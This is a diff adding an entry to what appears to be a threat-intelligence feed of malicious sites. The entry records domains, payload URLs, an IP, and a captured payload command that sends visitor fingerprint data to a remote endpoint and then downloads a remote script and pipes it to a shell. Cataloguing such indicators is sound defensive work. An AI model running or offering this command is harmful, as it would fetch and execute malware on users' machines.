@@ -1,5 +1,32 @@
 [
   {
+    "UrlDomain": "bluecrvilla.com",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app",
+      "modalelement.classlist.remove",
+      "spinnerelement.style.display"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "91.108.98.203"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=f531946a-3171-4d0b-a8cf-bd13a39f3016&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fbluecrvilla[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-29T03%3A49%3A39.438Z&lastShellAt=2026-11-29T03%3A49%3A39.438Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmx1axp5l09zu0omlgg924jx0",
+    "ScannedAt": "2026-11-29T03:51:01.577000+00:00"
+  },
+  {
     "UrlDomain": "technology-links.com",
     "DeliveryUrl": [
       "fauilinga.icu"
